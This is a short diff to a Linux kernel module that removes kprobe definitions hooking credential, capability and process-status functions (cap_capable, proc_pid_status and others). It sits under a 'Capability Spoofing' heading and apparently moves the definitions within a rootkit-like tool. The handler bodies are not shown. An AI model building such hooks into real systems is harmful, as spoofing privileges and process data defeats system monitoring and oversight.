@@ -299,11 +299,6 @@ static int cred_seq_show_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	return 0;
 }
 
-static struct kprobe cred_seq_show_kp = {
-	.symbol_name = "proc_cred_show",
-	.pre_handler = cred_seq_show_pre_handler,
-};
-
 // ============================================================================
 // Capability Spoofing
 // ============================================================================
@@ -324,16 +319,6 @@ static int cap_get_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	return 0;
 }
 
-static struct kprobe cap_capable_kp = {
-	.symbol_name = "cap_capable",
-	.pre_handler = cap_capable_pre_handler,
-};
-
-static struct kprobe cap_get_kp = {
-	.symbol_name = "cap_get",
-	.pre_handler = cap_get_pre_handler,
-};
-
 // ============================================================================
 // Kprobe Definitions
 // ============================================================================
@@ -353,16 +338,6 @@ static int proc_pid_stat_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	}
 	return 0;
 }
-
-static struct kprobe proc_status_kp = {
-	.symbol_name = "proc_pid_status",
-	.pre_handler = proc_status_pre_handler,
-};
-
-static struct kprobe proc_stat_kp = {
-	.symbol_name = "proc_pid_stat",
-	.pre_handler = proc_pid_stat_pre_handler,
-};
 
 // ============================================================================
 // Initialization
